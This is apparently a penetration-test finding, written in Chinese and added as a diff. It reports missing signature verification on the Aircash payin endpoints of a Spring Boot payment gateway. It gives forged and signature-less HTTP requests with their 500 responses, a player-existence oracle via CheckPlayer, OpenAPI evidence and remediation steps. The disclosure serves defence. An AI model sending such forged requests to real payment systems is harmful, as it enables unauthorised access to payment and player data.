@@ -1,0 +1,74 @@
+# Aircash payin 入站 Signature 验签缺失（Spring 支付网关）
+
+## 目标形态
+Spring Boot 支付网关，前置 Cloudflare。同一控制器下三个 Aircash 路由：
+
+| 路由 | 身份载体 | 实测行为 |
+|---|---|---|
+| `POST /aircash/payin/CreateAndConfirmPayment` | 请求体 `Signature`（规范声明） | **不校验**：伪造/省略返回逐字节相同的 500 NPE |
+| `POST /aircash/payin/CheckPlayer` | 同上 | **不校验**：`{"IsPlayer":false,...}` 可直接当存在性 oracle |
+| `POST /aircash/payout` | 请求体 `jwt`（jjwt 强制 parse） | 有门：`MalformedJwtException` |
+
+## 完整请求/响应样本（已脱敏，合成 PartnerUserID）
+
+### A. 伪造 Signature
+```
+POST /aircash/payin/CreateAndConfirmPayment HTTP/1.1
+Host: <PAYMENT_HOST>
+Content-Type: application/json
+
+{"Parameters":[{"Key":"PartnerUserID","Value":"ARTEX-NONEXIST-<rand>","Type":"String"}],"Signature":"ARTEX-NONEXIST-SIG-<rand>"}
+```
+```
+HTTP/1.1 500 (304B)
+{"timestamp":"...","status":500,"error":"Internal Server Error",
+ "exception":"java.lang.NullPointerException",
+ "message":"Cannot invoke \"java.math.BigDecimal.setScale(int, java.math.RoundingMode)\" because \"this.amount\" is null",
+ "path":"/aircash/payin/CreateAndConfirmPayment"}
+```
+
+### B. 完全省略 Signature
+```
+POST /aircash/payin/CreateAndConfirmPayment HTTP/1.1
+Host: <PAYMENT_HOST>
+Content-Type: application/json
+
+{"Parameters":[{"Key":"PartnerUserID","Value":"ARTEX-NONEXIST-<rand>","Type":"String"}]}
+```
+→ 500 / 304B，除 timestamp 外与 A 同长度、同 exception、同 message。**无 SIGNATURE_ERROR。**
+
+### C. 经 Cloudflare 公网同请求
+→ HTTP/2 500 / 304B，body 与源站直连一致（记录代理侧无需 --resolve）。
+
+### D. 对照：payout 有 jjwt 门
+```
+POST /aircash/payout  {"jwt":"ARTEX-NONEXIST-JWT-<rand>"}
+→ 500 / 313B {"exception":"io.jsonwebtoken.MalformedJwtException",
+              "message":"Invalid compact JWT string: Compact JWSs must contain exactly 2 period characters..."}
+```
+```
+POST /aircash/payout  {"Parameters":[...],"Signature":"ARTEX-NONEXIST-SIG-<rand>"}   (无 jwt)
+→ 500 / 214B {"exception":"java.lang.IllegalArgumentException",
+              "message":"CharSequence cannot be null or empty."}      # = jjwt.parse(null)
+```
+第二发说明 payout 侧根本不读 Aircash 的 Signature/Parameters。
+
+### E. OpenAPI 规范佐证（匿名可取）
+`GET /v3/api-docs.yaml`（实测 87422B）：
+- 三条 aircash path 均无本地 `security:` 覆盖；
+- `AircashCreateAndConfirmPaymentRequest.Signature` 类型为普通 `string`；
+- 整份 spec 的 `components` 中 `required` 声明数为 **0** → 规范层面可选，与实测一致。
+
+## 代码层面推断（未做反编译，仅为解释）
+`this.amount` 为 null 说明请求已进入把 Aircash 请求映射为内部 DTO 的处理器，且在 `setScale(2, HALF_UP)` 处崩溃 —— 即 Signature 从未参与任何校验分支（否则应在更早处抛出 SIGNATURE_ERROR 而不是走到金额处理）。
+
+## 影响与边界
+- 已证：签名门缺失，匿名请求可推进到支付创建前的金额处理逻辑；CheckPlayer 可做玩家存在性 oracle。
+- 未证：真实创建/入账。要证需提供合法 Amount 与真实 PartnerUserID（会触达真实商户逻辑，须由业务方在沙箱坐实）。
+- 与「整站无鉴权」区分：同 host 的 `/hdapp/{uuid}` 仍有 Spring Security Basic 401，payout 仍有 jjwt，说明这是 payin 分支的漏配。
+
+## 修复方向
+1. payin 两个端点加入统一签名过滤器（在参数绑定之前），失败返回 `SIGNATURE_ERROR`（而非 500）。
+2. 在 `@RequestPart`/DTO 上补 `@NotBlank` + 全局 `@ControllerAdvice` 把空金额映射为 400，避免异常信息泄露内部实现。
+3. OpenAPI 中把 `Signature` 标为 `required: true`，并用测试用例断言「空签名 ≠ 500」。
+4. CheckPlayer 同样纳入验签（当前是免验签 oracle）。
